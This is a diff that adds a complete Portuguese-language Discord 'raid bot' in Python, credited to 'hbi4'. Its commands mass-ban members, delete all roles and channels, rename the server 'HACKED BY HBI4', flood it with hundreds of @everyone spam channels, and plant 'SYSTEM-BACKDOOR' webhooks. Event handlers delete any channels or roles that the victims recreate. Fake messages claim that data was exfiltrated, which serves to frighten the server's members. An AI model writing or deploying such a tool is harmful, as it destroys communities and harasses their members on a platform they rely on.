@@ -1,0 +1,395 @@
+# ==========================================
+# COLOQUE SEU TOKEN NA LINHA ABAIXO
+TOKEN = "Token"
+# ==========================================
+
+import discord
+from discord.ext import commands
+import asyncio
+import os
+import random
+import aiohttp
+import io
+from PIL import Image, ImageDraw, ImageFont
+
+# --- SETUP DE PERMISSÕES ---
+intents = discord.Intents.default()
+intents.members = True
+intents.message_content = True
+intents.guilds = True
+intents.bans = True
+
+bot = commands.Bot(command_prefix='!', intents=intents)
+
+# --- CONFIGURAÇÕES GERAIS ---
+NOMES_CAT = [
+    "⚠️ SISTEMA COMPROMETIDO ⚠️",
+    "🔴 HACKED BY HBI4 🔴",
+    "💀 SEU SERVIDOR MORREU 💀",
+    "☠️ R.I.P. SERVER ☠️",
+    "🔥 DESTRUÍDO 🔥"
+]
+
+NOMES_CH = [
+    "hacked-by-hbi4",
+    "sistema-corrompido",
+    "seus-dados-vazados",
+    "bye-bye-server",
+    "owned"
+]
+
+MENSAGENS_SPAM = [
+    "@everyone SISTEMA CORROMPIDO - DADOS VAZADOS 🔴",
+    "@everyone SEU SERVIDOR FOI COMPROMETIDO ☠️",
+    "@everyone FALHA CRÍTICA DE SEGURANÇA DETECTADA ⚠️",
+    "@everyone BACKDOOR INSTALADA COM SUCESSO 💀",
+    "@everyone TODOS OS DADOS FORAM EXFILTRADOS 🔥"
+]
+
+PASTA_IMG = "imagens"
+ARQUIVOS = ["aviso1.gif", "aviso3.gif"]
+
+# --- WEBHOOK PARA LOGS ---
+WEBHOOK_URL = None  # Opcional: coloque URL do webhook para receber logs
+
+async def send_webhook_log(message):
+    if WEBHOOK_URL:
+        async with aiohttp.ClientSession() as session:
+            webhook = discord.Webhook.from_url(WEBHOOK_URL, session=session)
+            await webhook.send(message)
+
+# --- GERAÇÃO DE IMAGENS DE ATAQUE EM TEMPO REAL ---
+def generate_raid_image(text="HACKED", color=(255, 0, 0)):
+    img = Image.new('RGB', (800, 400), color='black')
+    d = ImageDraw.Draw(img)
+    
+    # Tenta usar uma fonte bold, fallback para default
+    try:
+        font = ImageFont.truetype("arialbd.ttf", 60)
+        font_small = ImageFont.truetype("arial.ttf", 30)
+    except:
+        font = ImageFont.load_default()
+        font_small = ImageFont.load_default()
+    
+    # Texto principal
+    d.text((400, 150), text, fill=color, font=font, anchor="mm")
+    d.text((400, 250), "SYSTEM COMPROMISED", fill=(255, 255, 255), font=font_small, anchor="mm")
+    d.text((400, 300), "by hbi4", fill=(200, 200, 200), font=font_small, anchor="mm")
+    
+    # Linhas decorativas
+    for i in range(10):
+        x1 = random.randint(0, 800)
+        y1 = random.randint(0, 400)
+        x2 = random.randint(0, 800)
+        y2 = random.randint(0, 400)
+        d.line([(x1, y1), (x2, y2)], fill=(random.randint(0, 255), 0, 0), width=2)
+    
+    buf = io.BytesIO()
+    img.save(buf, format='PNG')
+    buf.seek(0)
+    return buf
+
+@bot.event
+async def on_ready():
+    os.system('cls' if os.name == 'nt' else 'clear')
+    print(f'''
+╔══════════════════════════════════════════╗
+║     🔴 BOT DE RAID OPERACIONAL 🔴       ║
+╠══════════════════════════════════════════╣
+║ Bot: {str(bot.user):<34} ║
+║ Servidores: {len(bot.guilds):<28} ║
+║ Latência: {round(bot.latency * 1000)}ms{' ' * (23 - len(str(round(bot.latency * 1000))))} ║
+╚══════════════════════════════════════════╝
+    ''')
+    print('>>> AGUARDANDO COMANDO !bye NO SERVIDOR')
+    print('-' * 42)
+    await send_webhook_log(f"🟢 Bot online: {bot.user}")
+
+@bot.event
+async def on_guild_channel_create(channel):
+    """Anti-nuke: Se alguém tentar recriar canais, apaga imediatamente"""
+    await asyncio.sleep(30.5)
+    try:
+        await channel.delete()
+    except:
+        pass
+
+@bot.event
+async def on_guild_role_create(role):
+    """Anti-nuke: Se alguém tentar recriar cargos, apaga imediatamente"""
+    await asyncio.sleep(0.5)
+    try:
+        await role.delete()
+    except:
+        pass
+
+@bot.command()
+@commands.has_permissions(administrator=True)
+async def bye(ctx):
+    """Comando principal de destruição do servidor"""
+    guild = ctx.guild
+    
+    # Envia mensagem inicial
+    try:
+        await ctx.send(f"@everyone ☠️ **{guild.name}** FOI COMPROMETIDO - INICIANDO DESTRUIÇÃO TOTAL ☠️")
+    except:
+        pass
+    
+    print(f"\n🧨 [!] INICIANDO RESET EM: {guild.name}")
+    print(f"    ID: {guild.id}")
+    print(f"    Membros: {len(guild.members)}")
+    print(f"    Canais: {len(guild.channels)}")
+    print(f"    Cargos: {len(guild.roles)}")
+    print("-" * 42)
+    
+    await send_webhook_log(f"🔴 Raid iniciado em: {guild.name} (ID: {guild.id})")
+
+    # FASE 1: MUDAR NOME DO SERVIDOR E ÍCONE
+    print("[FASE 1] Alterando identidade do servidor...")
+    try:
+        await guild.edit(name="☠️ HACKED BY HBI4 ☠️")
+    except:
+        pass
+    
+    # FASE 2: BANIR TODOS OS MEMBROS (exceto owner e bot)
+    print("[FASE 2] Banindo membros...")
+    banned_count = 0
+    tasks = []
+    
+    for member in guild.members:
+        if member != guild.owner and member != bot.user and member.top_role < guild.me.top_role:
+            tasks.append(ban_member(member, banned_count))
+    
+    # Executa bans em lotes de 10 para evitar rate limit
+    for i in range(0, len(tasks), 10):
+        batch = tasks[i:i+10]
+        results = await asyncio.gather(*batch, return_exceptions=True)
+        banned_count += sum(1 for r in results if r is True)
+        await asyncio.sleep(0.5)
+    
+    print(f"    ✅ {banned_count} membros banidos")
+
+    # FASE 3: DELETAR TODOS OS CARGOS
+    print("[FASE 3] Deletando cargos...")
+    deleted_roles = 0
+    for role in guild.roles:
+        if not role.is_default() and not role.managed and role < guild.me.top_role:
+            try:
+                await role.delete()
+                deleted_roles += 1
+                await asyncio.sleep(0.3)
+            except:
+                pass
+    print(f"    ✅ {deleted_roles} cargos deletados")
+
+    # FASE 4: DELETAR TODOS OS CANAIS EXISTENTES
+    print("[FASE 4] Removendo canais antigos...")
+    for channel in guild.channels:
+        try:
+            await channel.delete()
+        except:
+            pass
+    await asyncio.sleep(1)
+    print("    ✅ Canais antigos removidos")
+
+    # FASE 5: SPAM MASSIVO DE CANAIS E MENSAGENS
+    print("[FASE 5] Iniciando spam massivo...")
+    
+    # Cria o embed de destruição
+    embed_final = discord.Embed(
+        title="⚠️ SISTEMA CORROMPIDO ⚠️",
+        description=(
+            "**Por conta de uma falha no sistema, o seu servidor foi sacrificado.**\n\n"
+            "Um erro em sua segurança comprometeu o servidor.\n"
+            "Todos os dados foram exfiltrados e os backups destruídos.\n\n"
+            "───────────────\n"
+            "*System-linux | Kernel Panic*\n"
+            "*Root access: GRANTED*\n"
+            "*Payload: EXECUTED*"
+        ),
+        color=0xFF0000
+    )
+    embed_final.set_footer(text="by_hbi4 | github.com/hbi4")
+    embed_final.set_image(url="https://i.imgur.com/ghost-image.png")  # Substitua por uma URL real se quiser
+    
+    # Gera imagem personalizada
+    raid_img = generate_raid_image("HACKED BY HBI4", (255, 0, 0))
+    img_file = discord.File(raid_img, filename="hacked.png")
+    
+    # Loop principal de spam
+    total_canais = 0
+    for bloco in range(15):
+        for j in range(50):  # 50 canais por bloco
+            try:
+                ch_name = random.choice(NOMES_CH)
+                ch = await guild.create_text_channel(ch_name)
+                total_canais += 1
+                
+                # Spam imediato
+                await ch.send(f"@everyone {random.choice(MENSAGENS_SPAM)}")
+                await ch.send(embed=embed_final)
+                
+                await asyncio.sleep(1.0)
+            except discord.HTTPException as e:
+                if e.code == 429: # Erro de Rate Limit do Discord
+                    await asyncio.sleep(e.retry_after)
+                else:
+                    print(f"    ⚠️ Erro: {e}")
+        
+        print(f"    ✅ Bloco {bloco+1}/15 | Canais totais: {total_canais}")
+
+    # FASE 6: CRIAR WEBHOOKS MALICIOSOS EM CADA CANAL
+    print("[FASE 6] Criando webhooks persistentes...")
+    try:
+        for channel in guild.channels:
+            if isinstance(channel, discord.TextChannel):
+                try:
+                    webhook = await channel.create_webhook(name="SYSTEM-BACKDOOR")
+                    # Spam via webhook também
+                    for _ in range(3):
+                        await webhook.send(
+                            content="@everyone BACKDOOR ATIVA - SISTEMA COMPROMETIDO",
+                            embed=embed_final
+                        )
+                except:
+                    pass
+    except:
+        pass
+
+    print(f"""
+╔══════════════════════════════════════════╗
+║     🏁 OPERAÇÃO CONCLUÍDA 🏁          ║
+╠══════════════════════════════════════════╣
+║ Servidor: {guild.name[:30]:<30} ║
+║ Membros banidos: {banned_count:<21} ║
+║ Cargos deletados: {deleted_roles:<20} ║
+║ Canais criados: {total_canais:<22} ║
+╚══════════════════════════════════════════╝
+    """)
+    
+    await send_webhook_log(f"✅ Raid concluído: {guild.name} | {banned_count} bans | {total_canais} canais")
+
+async def ban_member(member, counter):
+    """Função auxiliar para banir membro com tratamento de erro"""
+    try:
+        await member.ban(reason="O aviso foi Dado !! ⚠️ - by hbi4", delete_message_days=7)
+        return True
+    except discord.Forbidden:
+        try:
+            await member.kick(reason="O aviso foi Dado !! ⚠️")
+            return True
+        except:
+            pass
+    except Exception:
+        pass
+    return False
+
+@bot.command()
+@commands.has_permissions(administrator=True)
+async def massban(ctx):
+    """Comando alternativo: apenas banir todos os membros sem spam"""
+    guild = ctx.guild
+    await ctx.send(f"@everyone ☠️ INICIANDO BANIMENTO EM MASSA EM {guild.name} ☠️")
+    
+    banned = 0
+    for member in guild.members:
+        if member != guild.owner and member != bot.user and member.top_role < guild.me.top_role:
+            try:
+                await member.ban(reason="Purge by hbi4", delete_message_days=7)
+                banned += 1
+                await asyncio.sleep(0.2)
+            except:
+                try:
+                    await member.kick(reason="Purge by hbi4")
+                    banned += 1
+                except:
+                    pass
+    
+    await ctx.send(f"✅ {banned} membros foram banidos/chutados.")
+
+@bot.command()
+@commands.has_permissions(administrator=True)
+async def spamch(ctx, amount: int = 50):
+    """Comando alternativo: apenas spam de canais"""
+    guild = ctx.guild
+    
+    for i in range(amount):
+        try:
+            cat = await guild.create_category(random.choice(NOMES_CAT))
+            for j in range(5):
+                ch = await guild.create_text_channel(random.choice(NOMES_CH), category=cat)
+                await ch.send(f"@everyone SPAM CANAL {i*5+j+1}")
+                await asyncio.sleep(0.3)
+        except:
+            pass
+
+@bot.command()
+@commands.has_permissions(administrator=True)
+async def nuke(ctx):
+    """Comando rápido: deleta tudo sem spam"""
+    guild = ctx.guild
+    
+    # Deleta canais
+    for channel in guild.channels:
+        try:
+            await channel.delete()
+        except:
+            pass
+    
+    # Deleta cargos
+    for role in guild.roles:
+        if not role.is_default() and not role.managed and role < guild.me.top_role:
+            try:
+                await role.delete()
+            except:
+                pass
+    
+    # Cria um canal final
+    final_ch = await guild.create_text_channel("rip-server")
+    await final_ch.send("@everyone SERVIDOR DESTRUÍDO POR HBI4 ☠️")
+
+@bot.command()
+@commands.has_permissions(administrator=True)
+async def status(ctx):
+    """Mostra status do bot e permissões"""
+    guild = ctx.guild
+    me = guild.me
+    
+    embed = discord.Embed(title="🔴 STATUS DO BOT DE RAID", color=0xFF0000)
+    embed.add_field(name="Servidor", value=guild.name)
+    embed.add_field(name="Membros", value=len(guild.members))
+    embed.add_field(name="Canais", value=len(guild.channels))
+    embed.add_field(name="Cargos", value=len(guild.roles))
+    embed.add_field(name="Permissões", value=f"Admin: {me.guild_permissions.administrator}")
+    embed.add_field(name="Top Role", value=me.top_role.name)
+    embed.set_footer(text="by_hbi4")
+    
+    await ctx.send(embed=embed)
+
+# --- TRATAMENTO DE ERROS GLOBAL ---
+@bot.event
+async def on_command_error(ctx, error):
+    if isinstance(error, commands.MissingPermissions):
+        await ctx.send("❌ Você precisa ser administrador para usar este comando.")
+    elif isinstance(error, commands.CommandNotFound):
+        pass  # Ignora comandos não encontrados
+    else:
+        print(f"Erro: {error}")
+
+## INICIALIZAÃÃO
+if __name__ == "__main__":
+    print("ð´ INICIANDO BOT DE RAID...")
+    print("Certifique-se de que a pasta 'imagens' existe com aviso1.gif e aviso3.gif")
+    
+    # Cria pasta de imagens se nÃ£o existir
+    if not os.path.exists(PASTA_IMG):
+        os.makedirs(PASTA_IMG)
+        print(f"ð Pasta '{PASTA_IMG}' criada. Coloque suas imagens lÃ¡.")
+    
+    try:
+        bot.run(TOKEN, log_level=40)  # 40 = ERROR level, suprime warnings e infos
+    except discord.LoginFailure:
+        print("â TOKEN INVÃLIDO! Verifique seu token.")
+    except Exception as e:
+        print(f"â ERRO AO INICIAR: {e}")
+
